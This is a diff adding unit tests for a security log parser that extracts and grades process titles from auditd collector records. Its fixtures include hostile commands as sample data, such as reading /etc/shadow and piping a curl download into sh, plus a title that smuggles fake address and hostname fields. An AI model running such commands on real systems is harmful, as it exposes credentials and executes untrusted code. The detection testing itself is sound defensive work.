@@ -289,6 +289,106 @@ describe("parseAuditdLog — the whole command of a collector record (#4207)", (
   });
 });
 
+describe("parseAuditdLog — the process title of a collector record without a command (#4219)", () => {
+  // The collector writes the title without quotes, and only when the record has no command.
+  const LAYOUT = " redactors= containerid=";
+  const record = (
+    title: string,
+    { type = "AUOMS_EXECVE", success = "no", exe = "/usr/bin/x", node = "", after = LAYOUT, serial = 1 } = {},
+  ) =>
+    `type=${type} audit(1764928800.123:${serial}): SchemaVersion="1" ${node}success=${success} exit=-2 pid=10 user=root uid=0 comm="x" exe="${exe}" proctitle=${title}${after}`;
+  const one = (line: string) => parseAuditdLog(line).events[0];
+  const FAILED_START = "Program failed to start another program (AUOMS_EXECVE)";
+
+  it.each([
+    ["cat /etc/shadow", ["T1003.008"]],
+    ['bash -c "curl http://example.com/x | sh"', ["T1059.004", "T1105"]],
+  ])("stores and grades the whole title of a failed start: %s", (title, techniques) => {
+    const e = one(record(title));
+    expect(e.canonical?.process?.commandLine).toBe(title);
+    expect(e.description).toBe(`auditd ${FAILED_START} — acct=root | cmd=${title} | res=failed`);
+    expect(e.canonical?.event.outcome).toBe("failed");
+    expect(e.severity).toBe("Medium");
+    expect(e.mitreTechniques).toEqual(expect.arrayContaining(techniques));
+  });
+
+  it("stores and grades the whole title of a system-call record", () => {
+    const e = one(record("cat /etc/shadow", { type: "AUOMS_SYSCALL", success: "yes" }));
+    expect(e.description).toBe("auditd System call (AUOMS_SYSCALL) — acct=root | cmd=cat /etc/shadow");
+    expect(e.severity).toBe("Medium");
+    expect(e.mitreTechniques).toContain("T1003.008");
+  });
+
+  it("keeps two titles of one program in two rows", () => {
+    const titles = ["python3 /srv/a.py", "python3 /srv/b.py"];
+    const { events } = parseAuditdLog(titles.map((t, i) => record(t, { serial: i + 1 })).join("\n"));
+    expect(events.map((e) => e.canonical?.process?.commandLine).sort()).toEqual(titles);
+  });
+
+  it("does not read the words of a title as fields of the record", () => {
+    const title = "python3 run.py addr=198.51.100.9 hostname=evil.example.test node=web02 res=failed key=k1";
+    const options = { type: "AUOMS_SYSCALL", success: "yes", exe: "/usr/bin/python3" };
+    const { events, iocs, hostname } = parseAuditdLog(record(title, options));
+    expect(events[0].description).toBe(`auditd System call (AUOMS_SYSCALL) — acct=root | cmd=${title}`);
+    expect(events[0].asset).toBeUndefined();
+    expect(hostname).toBe("");
+    expect(events[0].srcIp).toBeUndefined();
+    expect(events[0].canonical?.network).toBeUndefined();
+    expect(events[0].canonical?.event.outcome).toBeUndefined();
+    expect(iocs.map((i) => i.value)).not.toContain("198.51.100.9");
+    expect(iocs.map((i) => i.value)).not.toContain("evil.example.test");
+    expect(one(record(title, { ...options, node: "node=db01 " })).asset).toBe("db01");
+  });
+
+  it.each([
+    ["the older layout, without redactors=", "cat /etc/shadow", " containerid="],
+    ["a record with no field after the title", "cat /etc/shadow", ""],
+    ["a title that holds the end names", 'cat /etc/shadow redactors= containerid= cmdline="x"', LAYOUT],
+  ])("reads the whole title from %s", (_layout, title, after) => {
+    const e = one(record(title, { after }));
+    expect(e.canonical?.process?.commandLine).toBe(title);
+    expect(e.severity).toBe("Medium");
+    expect(e.description).toContain(FAILED_START);
+  });
+
+  it("keeps the command and the wording of a failed start that has its own command", () => {
+    const e = one(record("").replace("proctitle=", 'cmdline="./tool proctitle=abc"'));
+    expect(e.canonical?.process?.commandLine).toBe("./tool proctitle=abc");
+    expect(e.description).toContain("Command executed (AUOMS_EXECVE)");
+  });
+
+  it("does not raise the title of cron housekeeping", () => {
+    const title = '/bin/sh -c "cd / && run-parts --report /etc/cron.hourly"';
+    const e = one(record(title, { exe: "/usr/bin/dash" }));
+    expect(e.canonical?.process?.commandLine).toBe(title);
+    expect(e.severity).toBe("Low");
+    expect(e.mitreTechniques).not.toContain("T1053.003");
+  });
+
+  it("reads a title that is one quoted argument without its outer quotes", () => {
+    expect(one(record('"my daemon"')).canonical?.process?.commandLine).toBe("my daemon");
+  });
+
+  it("names the program when a failed start has no title", () => {
+    const e = one(record("").replace(" proctitle=", ""));
+    expect(e.description).toBe(`auditd ${FAILED_START} — acct=root | exe=/usr/bin/x | res=failed`);
+  });
+
+  it.each([
+    ["quoted", '"cat /etc/shadow"'],
+    ["hex", "636174002F6574632F736861646F77"],
+  ])("reads a raw PROCTITLE record as before: %s", (_form, value) => {
+    const e = one(
+      [
+        'type=SYSCALL msg=audit(1764928800.123:9): syscall=59 success=no exit=-2 pid=10 uid=0 comm="cat" exe="/usr/bin/cat"',
+        `type=PROCTITLE msg=audit(1764928800.123:9): proctitle=${value}`,
+      ].join("\n"),
+    );
+    expect(e.canonical?.process?.commandLine).toBe("cat /etc/shadow");
+    expect(e.description).not.toContain("Program failed to start");
+  });
+});
+
 describe("parseAuditdLog — a leading node= prefix (#3369)", () => {
   const nodeLog = [
     'node=web-01.example.test type=SYSCALL msg=audit(1764928800.123:4567): arch=c000003e syscall=59 success=yes exit=0 pid=2271 uid=0 comm="curl" exe="/usr/bin/curl"',
